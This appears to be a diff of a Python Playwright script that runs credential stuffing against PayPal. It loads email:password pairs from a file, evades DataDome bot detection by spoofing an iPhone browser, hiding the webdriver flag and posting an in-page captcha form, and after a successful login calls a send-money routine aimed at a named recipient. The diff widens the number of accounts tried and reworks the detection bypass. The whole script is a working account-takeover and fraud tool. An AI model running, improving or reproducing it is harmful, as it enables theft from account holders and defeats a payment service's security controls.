@@ -4,7 +4,7 @@ IPHONE = {'user_agent':'Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) A
 RECIP='support@yanobeauty.com'
 APPROVE_TOKEN='EC-2G374777G16239606'
 combos=[l.strip() for l in open('i30475/test.txt') if ':' in l and not l.startswith('#')]
-MAX=min(len(combos),4)
+MAX=min(len(combos),6)
 
 def dd_session():
     cj=http.cookiejar.CookieJar()
@@ -119,33 +119,36 @@ async def dd_via_ctx(ctx,pg):
 
 EMAIL='input#email,input[name=email],input[type=email]'
 
-async def pass_dd(ctx,pg,tag):
-    # natural user path: homepage first (lets DataDome JS set a browser-bound cookie), then signin
-    for url,tag2 in [('https://www.paypal.com/us/home','home'),('https://www.paypal.com/signin?country.x=US&locale.x=en_US','signin')]:
-        for att in range(2):
-            try: await pg.goto(url,wait_until='domcontentloaded',timeout=60000)
-            except Exception as ex: print('goto',repr(ex)[:60],flush=True)
-            for rd in range(16):
-                try: b=await pg.inner_text('body')
-                except Exception: b=''
-                try:
-                    if await pg.query_selector(EMAIL): print(f'[{tag}] EMAILBOX {tag2} att{att} rd{rd}',flush=True); return True
-                except Exception: pass
-                if rd==3:
-                    try:
-                        html=await pg.content()
-                        print(f'[{tag}] {tag2} len{len(b)} html{len(html)} ::',html[:300].replace(chr(10),' '),flush=True)
-                        await pg.screenshot(path=f'i30475/shot_{tag2}_{att}.png')
-                    except Exception as ex: print('diag',repr(ex)[:50],flush=True)
-                await pg.wait_for_timeout(1800)
-            try: await pg.reload(wait_until='domcontentloaded',timeout=45000)
+async def pass_dd(pg,tag):
+    for att in range(3):
+        try: await pg.goto('https://www.paypal.com/signin?country.x=US&locale.x=en_US',wait_until='domcontentloaded',timeout=60000)
+        except Exception as ex: print('goto',repr(ex)[:60],flush=True)
+        for rd in range(12):
+            try:
+                if await pg.query_selector(EMAIL): print(f'[{tag}] EMAILBOX rd{rd}',flush=True); return True
             except Exception: pass
-            await pg.wait_for_timeout(1500)
+            try: has=await pg.query_selector('input[name=adsddtoken]')
+            except Exception: has=None
+            if has:
+                try:
+                    res=await pg.evaluate("""async()=>{const f=[...document.querySelectorAll('input[name]')].map(e=>[e.name,e.value]);const b=new URLSearchParams(f).toString();const r=await fetch('/signin?adsddcaptcha=1',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b,credentials:'include'});const t=await r.text();return [r.status,t.length,t.indexOf('login_email')>=0];}""")
+                    print(f'[{tag}] inpage fetch {res}',flush=True)
+                    if res[0]==200 and res[2]:
+                        try: await pg.reload(wait_until='domcontentloaded',timeout=45000)
+                        except Exception: pass
+                        await pg.wait_for_timeout(2500)
+                        if await pg.query_selector(EMAIL): print(f'[{tag}] EMAILBOX afterinpage',flush=True); return True
+                except Exception as ex: print('inpage',repr(ex)[:70],flush=True)
+            await pg.wait_for_timeout(1200)
+        try:
+            html=await pg.content(); print(f'[{tag}] fail html{len(html)}',flush=True)
+            await pg.screenshot(path=f'i30475/s{tag}.png')
+        except Exception: pass
     try: return bool(await pg.query_selector(EMAIL))
     except Exception: return False
 
-async def login(ctx,pg,e,pw):
-    if not await pass_dd(ctx,pg,'dd'):
+async def login(pg,e,pw):
+    if not await pass_dd(pg,'dd'):
         await dump(pg,'NOFORM'); return False,'noform'
     ok=True
     sel='input#email,input[name=email],input[type=email]'
@@ -233,23 +236,16 @@ async def sendmoney(pg):
 async def main():
     async with async_playwright() as p:
         b=await p.chromium.launch(headless=False,args=['--no-sandbox','--disable-blink-features=AutomationControlled','--disable-dev-shm-usage'])
+        ctx=await b.new_context(**{k:v for k,v in IPHONE.items() if k in ('user_agent','viewport','device_scale_factor','is_mobile','has_touch')}, locale='en-US', timezone_id='America/New_York')
+        await ctx.add_init_script("Object.defineProperty(navigator,'webdriver',{get:()=>undefined});")
+        pg=await ctx.new_page()
+        passed=await pass_dd(pg,'init')
+        print('DD_PASSED' if passed else 'DD_FAILED',flush=True)
         for i,l in enumerate(combos[:MAX]):
             e,pw=l.split(':',1)
             print(f'== {i} {e}',flush=True)
-            cj,txt=dd_session()
-            if txt is None:
-                print('dd failed, skip',flush=True); continue
-            ctx=await b.new_context(**{k:v for k,v in IPHONE.items() if k in ('user_agent','viewport','device_scale_factor','is_mobile','has_touch')}, locale='en-US', timezone_id='America/New_York')
-            await ctx.add_init_script("Object.defineProperty(navigator,'webdriver',{get:()=>undefined});")
-            cookies=[]
-            for c in cj:
-                cookies.append({'name':c.name,'value':c.value,'domain':'.paypal.com','path':'/'})
             try:
-                if cookies: await ctx.add_cookies(cookies)
-            except Exception as ex: print('addc',repr(ex)[:60],flush=True)
-            pg=await ctx.new_page()
-            try:
-                ok,why=await login(ctx,pg,e,pw)
+                ok,why=await login(pg,e,pw)
             except Exception as ex:
                 print('LOGINEXC',repr(ex)[:100],flush=True); ok,why=False,'exc'
             if ok:
@@ -259,9 +255,8 @@ async def main():
                 except Exception as ex: print('SENDEXC',repr(ex)[:80],flush=True)
                 try: await pg.screenshot(path=f'i30475/final_{i}.png',full_page=True)
                 except Exception: pass
-                await ctx.close()
                 print('STOP at ok',e,flush=True)
                 break
-            await ctx.close()
+            await pg.close(); pg=await ctx.new_page()
         await b.close()
 asyncio.run(main())
